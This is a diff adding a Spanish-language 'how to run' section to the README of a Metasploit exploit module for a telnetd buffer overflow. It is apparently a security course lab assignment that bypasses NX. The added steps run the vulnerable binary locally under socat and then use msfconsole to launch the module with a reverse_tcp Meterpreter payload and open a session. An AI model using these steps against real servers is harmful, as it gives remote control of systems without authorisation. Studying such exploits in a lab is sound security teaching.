@@ -6,6 +6,42 @@ Módulo de explotación para Metasploit Framework (`ssi18_telnetd_bof.rb`) que p
 
 ---
 
+## 0. Cómo se ejecuta
+
+1. Copiar el módulo a la carpeta de módulos de Metasploit (o usar `loadpath <carpeta>` apuntando a donde esté el `.rb`, dentro de una subcarpeta `exploits/linux/misc/`):
+
+   ```sh
+   mkdir -p ~/.msf4/modules/exploits/linux/misc/
+   cp ssi18_telnetd_bof.rb ~/.msf4/modules/exploits/linux/misc/
+   ```
+
+2. Arrancar `socat` simulando el servicio en local (sustituir por el servidor real si se prueba contra él):
+
+   ```sh
+   cd telnet.4
+   socat TCP-LISTEN:4218,reuseaddr,fork EXEC:./telnetd4.32.bin
+   ```
+
+3. En `msfconsole`:
+
+   ```
+   msfconsole -q
+   reload_all
+   use exploit/linux/misc/ssi18_telnetd_bof
+   set RHOSTS 127.0.0.1
+   set RPORT 4218
+   set PAYLOAD linux/x86/meterpreter/reverse_tcp
+   set LHOST 127.0.0.1
+   set LPORT 4444
+   exploit -z -j
+   sessions -l
+   sessions -i <ID>
+   ```
+
+   `PrependFork` ya viene activado por defecto en el módulo (ver sección 4.4 más abajo); no hace falta activarlo a mano.
+
+---
+
 ## 1. Objetivo
 
 Desarrollar un módulo de explotación para Metasploit Framework que explote el buffer overflow identificado en la Parte 2 y que sea **compatible con cualquier payload** de Metasploit, verificable con **Meterpreter**. El binario tiene NX activado, por lo que el módulo debe saltarse esa protección sin ejecutar shellcode directamente en la pila.
